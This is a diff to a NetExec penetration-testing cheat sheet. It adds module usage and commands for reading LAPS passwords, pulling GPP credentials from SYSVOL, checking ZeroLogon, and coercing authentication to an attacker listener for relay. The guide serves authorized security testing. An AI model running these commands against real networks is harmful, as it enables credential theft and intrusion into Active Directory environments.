@@ -41,6 +41,54 @@ nxc smb <TARGET_RANGE>           # Address range, for example 10.0.0.10-20
 nxc smb <TARGETS_FILE>           # File containing targets
 ```
 
+## Modules
+
+Reference: [Cool Tools: NetExec (NXC) - Modules Deep Dive](https://raxis.com/blog/cool-tools-netexec-nxc-modules-deep-dive/)
+
+Modules are protocol-specific extensions. SMB modules and LDAP modules are not interchangeable, so list modules for the protocol you are targeting.
+
+```bash
+nxc smb -L
+nxc ldap -L
+```
+
+Check the options for a module before running it:
+
+```bash
+nxc smb -M <MODULE> --options
+nxc ldap -M <MODULE> --options
+```
+
+Run a module with the normal authentication options:
+
+```bash
+nxc <PROTOCOL> <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M <MODULE>
+```
+
+Some modules accept additional options with `-o`:
+
+```bash
+nxc <PROTOCOL> <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M <MODULE> \
+  -o OPTION=<VALUE>
+```
+
+High-value modules:
+
+| Module | Protocol | Use |
+|---|---|---|
+| `gpp_password` | SMB | Encrypted passwords in SYSVOL GPP XML files |
+| `gpp_autologin` | SMB | AutoLogon credentials stored through GPP |
+| `laps` | LDAP | Read LAPS passwords with sufficient AD rights |
+| `zerologon` | SMB | Check for CVE-2020-1472 without exploiting it |
+| `coerce_plus` | SMB | Test multiple authentication coercion techniques |
+
+Module tips:
+
+* Run credential-free checks such as `zerologon` before authenticated enumeration.
+* Read `--options` for every module; some flags materially change the collection.
+* Pipe noisy modules through `| tee <OUTPUT_FILE>` so results are preserved.
+* Recheck `-L` after updating NetExec because modules are added, renamed, and consolidated often.
+
 ## Authentication
 
 Null session:
@@ -399,7 +447,10 @@ nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M handlekatz
 
 ### LAPS
 
+Read LAPS passwords with an account that has the required AD permissions:
+
 ```bash
+nxc ldap <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M laps
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --laps
 nxc ldap <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --laps
 ```
@@ -427,6 +478,8 @@ nxc ldap <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' \
 ```
 
 ### Group Policy Preferences
+
+Microsoft patched the GPP credential issue in 2014, but upgraded environments may still contain legacy XML in SYSVOL.
 
 ```bash
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M gpp_password
@@ -487,8 +540,11 @@ nxc ldap <TARGET_IP> -u <USERS_FILE> -p <PASSWORDS_FILE> \
 ZeroLogon, CVE-2020-1472:
 
 ```bash
-nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M zerologon
+nxc smb <DC_IP> -u '' -p '' -M zerologon
+nxc smb <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -M zerologon
 ```
+
+The module checks the vulnerable condition without completing the attack. Run the unauthenticated check early.
 
 PetitPotam:
 
@@ -516,12 +572,16 @@ nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M nopac
 
 ### Coercion Checks
 
-Coerce with multiple techniques:
+Test multiple coercion techniques:
 
 ```bash
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M coerce_plus
+
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M coerce_plus \
   -o LISTENER=<ATTACKER_IP>
 ```
+
+A host that coerces authentication is a relay candidate. Pair it with the appropriate listener and relay tooling only within the authorized scope.
 
 Individual checks:
 
